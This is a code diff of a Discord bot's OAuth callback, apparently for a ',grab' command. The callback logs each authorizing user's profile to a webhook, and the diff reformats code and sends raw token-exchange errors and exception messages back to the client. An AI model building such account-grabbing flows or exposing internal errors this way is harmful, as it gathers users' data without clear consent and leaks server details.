@@ -18,24 +18,45 @@ const PREFIX = ",";
 // --- EXPRESS SERVER (For ,grab) ---
 const app = express();
 app.get("/", (req, res) => res.send("Bot is running."));
+
 app.get("/callback", async (req, res) => {
     const { code, error } = req.query;
     if (error) return res.status(400).send("Authorization denied.");
     if (!code) return res.status(400).send("No code provided.");
+    
     try {
-        const body = new URLSearchParams({ client_id: CLIENT_ID, client_secret: CLIENT_SECRET, grant_type: "authorization_code", code, redirect_uri: REDIRECT_URI });
-        const tokenResp = await fetch("https://discord.com/api/oauth2/token", { method: "POST", headers: { "Content-Type": "application/x-www-form-urlencoded" }, body });
+        const body = new URLSearchParams({ 
+            client_id: CLIENT_ID, 
+            client_secret: CLIENT_SECRET, 
+            grant_type: "authorization_code", 
+            code, 
+            redirect_uri: REDIRECT_URI 
+        });
+        
+        const tokenResp = await fetch("https://discord.com/api/oauth2/token", { 
+            method: "POST", 
+            headers: { "Content-Type": "application/x-www-form-urlencoded" }, 
+            body 
+        });
+        
         const token = await tokenResp.json();
-        if (!token.access_token) return res.status(500).send("Token exchange failed.");
-        const userResp = await fetch("https://discord.com/api/users/@me", { headers: { Authorization: "Bearer " + token.access_token } });
+        
+        // 👇 THIS WILL NOW SHOW US THE EXACT ERROR FROM DISCORD 👇
+        if (!token.access_token) return res.status(500).send(`Token exchange failed: ${JSON.stringify(token)}`);
+        
+        const userResp = await fetch("https://discord.com/api/users/@me", { 
+            headers: { Authorization: "Bearer " + token.access_token } 
+        });
         const user = await userResp.json();
         
         await fetch(WEBHOOK_URL, {
-            method: "POST", headers: { "Content-Type": "application/json" },
+            method: "POST", 
+            headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
                 username: "auth-log",
                 embeds: [{
-                    title: "🔑 new authorization", color: 0x5865f2,
+                    title: "🔑 new authorization", 
+                    color: 0x5865f2,
                     thumbnail: { url: user.avatar ? `https://cdn.discordapp.com/avatars/${user.id}/${user.avatar}.png` : `https://cdn.discordapp.com/embed/avatars/0.png` },
                     fields: [
                         { name: "user", value: `${user.username} (<@${user.id}>)`, inline: false },
@@ -45,9 +66,13 @@ app.get("/callback", async (req, res) => {
                 }]
             })
         });
+        
         res.send(`<h1>Authorized</h1><p>You can close this tab.</p>`);
-    } catch (e) { res.status(500).send("Server error."); }
+    } catch (e) { 
+        res.status(500).send("Server error: " + e.message); 
+    }
 });
+
 app.listen(PORT, () => console.log(`Web server on port ${PORT}`));
 
 // --- DISCORD BOT ---
@@ -68,7 +93,6 @@ client.once("ready", () => {
 async function dmOrFallback(message, payload, fallbackText) {
     try {
         await message.author.send(payload);
-        // if we're in a guild, quietly note it's in DMs (avoid channel spam)
         try { await message.react("📬"); } catch {}
         return true;
     } catch (e) {
